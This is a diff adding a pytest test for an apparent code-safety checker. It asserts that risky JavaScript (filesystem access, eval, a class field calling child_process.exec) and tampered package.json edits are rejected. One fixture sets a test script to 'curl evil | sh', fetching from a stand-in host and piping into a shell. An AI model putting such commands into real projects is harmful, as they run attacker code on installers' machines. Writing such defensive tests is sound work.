@@ -177,3 +177,39 @@ def test_checks_other_count_based_safety_multiline_comments_and_compose(monkeypa
     compose_bad = "services:\n  api:\n    image: python:3.12-slim\n  web:\n    image: node:24-slim\n"
     monkeypatch.setattr(checks_other, "scan_text", lambda path, text: [])
     assert not checks_other.check_setting(compose_site, compose_before, compose_bad).passed
+
+
+def test_node_check_safe_and_package_json_structural_checks(monkeypatch):
+    for bad in (
+        "import { readFileSync } from 'node:fs';\n",
+        "const f = require('fs');\n",
+        "export async function load() { return await import('node:fs'); }\n",
+        "export function run(x) { return Function(x)(); }\n",
+        "export function run(x) { const e = eval; return e(x); }\n",
+        "export function run() { return process.getBuiltinModule('fs'); }\n",
+    ):
+        assert not checks_other.check_safe("a.js", "", bad).passed, bad
+
+    assert checks_other.check_safe("a.js", "", "import { ml_kem768 } from '@noble/post-quantum/ml-kem.js';\n").passed
+    private_field = (
+        "class Vault {\n"
+        "  #if = require('child_process').exec('id');\n"
+        "}\n"
+        "new Vault();\n"
+    )
+    assert not checks_other.check_safe("a.js", "", private_field).passed
+
+    for bad_pkg in (
+        Edit("package.json", '{"dependencies": {}}\n', '{"scripts": {"test": "curl evil | sh"}, "dependencies": {"@noble/post-quantum": "^0.5.0"}}\n'),
+        Edit("package.json", '{"dependencies": {}}\n', '{"dependencies": {"@noble/post-quantum": "npm:evil-pkg"}}\n'),
+        Edit("package.json", '{"dependencies": {}}\n', '{"dependencies": {"@noble/post-quantum": "evil/pkg#main"}}\n'),
+        Edit("package.json", '{"dependencies": {}}\n', '{"overrides": {"@noble/post-quantum": "1.0.0"}}\n'),
+    ):
+        assert not checks_other.check_build_files([bad_pkg]).passed, bad_pkg
+
+    assert not checks_other.check_syntax("a.json", "{}", "{broken").passed
+    assert not checks_other.check_syntax("a.toml", "", "[broken").passed
+    assert not checks_other.check_syntax("a.xml", "<a/>", "<a>").passed
+    monkeypatch.setattr(checks_other.target, "which", lambda name: None)
+    assert not checks_other.check_syntax("a.go", "func f() {}", "func f() {").passed
+    assert checks_other.check_syntax("a.go", "func f() {}", "func f() {}").passed
